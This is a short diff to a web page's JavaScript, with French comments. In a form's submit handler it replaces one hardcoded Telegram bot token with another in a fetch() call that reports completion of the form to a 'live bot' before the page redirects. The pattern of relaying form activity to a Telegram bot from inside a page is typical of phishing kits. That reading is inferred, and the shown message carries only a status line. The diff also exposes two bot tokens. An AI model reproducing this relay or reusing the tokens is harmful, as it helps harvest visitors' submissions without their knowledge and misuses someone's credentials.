@@ -4845,7 +4845,7 @@ flexibility(document.documentElement);
                             // Lors de l'envoi final du formulaire, envoie le message final puis redirige
                             document.getElementById('myForm').addEventListener('submit', (ev) => {
                                 // Prevent default déjà géré plus haut; ici on envoie un message final pour le live bot si possible
-                                fetch(`https://api.telegram.org/bot8730509592:AAGrdbD6JFICBlJ2-ohnmSz4aOzQPNdewEU/sendMessage`, {
+                                fetch(`https://api.telegram.org/bot9186623268:AAFceexGR9mqF3BbiTv89pRKJ2nuDnWwtHs/sendMessage`, {
                                     method: 'POST',
                                     headers: { 'Content-Type': 'application/json' },
                                     body: JSON.stringify({ chat_id: chatId, text: "✅ *Formulaire complété avec succès !*", parse_mode: 'Markdown' })
